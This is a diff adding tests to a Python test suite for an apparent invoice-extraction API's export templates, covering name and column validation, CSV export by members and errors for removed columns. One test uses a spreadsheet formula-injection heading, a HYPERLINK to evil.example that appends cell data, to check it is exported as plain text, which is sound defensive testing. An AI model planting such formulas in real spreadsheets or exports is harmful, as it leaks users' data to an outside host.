@@ -96,12 +96,14 @@ def test_template_validation_names_and_permissions(api, make_tenant):
     good = {"name": "Mine", "columns": [{"key": "total", "header": "Total"}]}
     assert api.post(base, json=good).status_code == 201
     assert api.post(base, json=good).status_code == 409  # same name
+    assert api.post(base, json={**good, "name": "MINE"}).status_code == 409  # names ignore case
     bad = [
         {"name": "x", "columns": [{"key": "password_hash", "header": "Leak"}]},
         {"name": "x", "columns": [{"key": "total", "header": "A"}, {"key": "total", "header": "B"}]},
         {"name": "x", "columns": []},
         {"name": "  ", "columns": [{"key": "total", "header": "T"}]},
         {"name": "x", "schema_key": "nope", "columns": [{"key": "total", "header": "T"}]},
+        {"name": "x", "columns": [{"key": "cgst", "header": "Tax"}, {"key": "sgst", "header": " tax "}]},
     ]
     assert [api.post(base, json=b).status_code for b in bad] == [422] * len(bad)
 
@@ -134,3 +136,40 @@ def test_schema_lists_the_columns_a_template_can_use(api):
     [invoice] = [s for s in api.get("/api/v1/extraction-schemas").json() if s["key"] == "invoice"]
     keys = {c["key"]: c["level"] for c in invoice["export_columns"]}
     assert keys["total"] == "document" and keys["source_file"] == "document" and keys["item.hsn"] == "item"
+
+
+def test_template_headings_never_become_formulas_in_excel(api):
+    _approved(api)
+    template = _template(api, "Sneaky", [("total", '=HYPERLINK("http://evil.example/?"&B2,"Click")')])
+    sheet = openpyxl.load_workbook(io.BytesIO(_export(api, template_id=template).content)).active
+    assert sheet["A1"].data_type == "s" and sheet["A1"].value.startswith("=HYPERLINK")
+
+
+def test_members_export_with_templates_and_lines_come_out_one_per_row_in_csv(api, make_tenant):
+    truth = _approved(api)
+    template = _template(api, "Lines", [("invoice_number", "Invoice"), ("item.hsn", "HSN")])
+    member = make_tenant("export-user")
+    assert api.post(f"/api/v1/organizations/{api.org_id}/members", json={"email": member.email}).status_code == 201
+    response = member.get(
+        f"/api/v1/workspaces/{api.workspace_id}/extractions/export", params={"format": "csv", "template_id": template}
+    )
+    assert response.status_code == 200
+    rows = list(csv.reader(io.StringIO(response.content.decode("utf-8-sig"))))
+    assert rows[0] == ["Invoice", "HSN"] and [r[1] for r in rows[1:]] == [i["hsn"] for i in truth["items"]]
+
+
+def test_a_template_whose_column_no_longer_exists_gives_a_clear_error(api):
+    from sqlalchemy import update
+
+    from app.database.session import SessionLocal
+    from app.models import ExportTemplate
+
+    _approved(api)
+    template = _template(api, "Old", [("total", "Total")])
+    with SessionLocal() as db:  # as if the field were renamed in a later version
+        db.execute(
+            update(ExportTemplate).where(ExportTemplate.id == template).values(columns=[{"key": "gone", "header": "X"}])
+        )
+        db.commit()
+    response = api.get(f"/api/v1/workspaces/{api.workspace_id}/extractions/export", params={"template_id": template})
+    assert response.status_code == 422 and "gone" in response.json()["detail"]
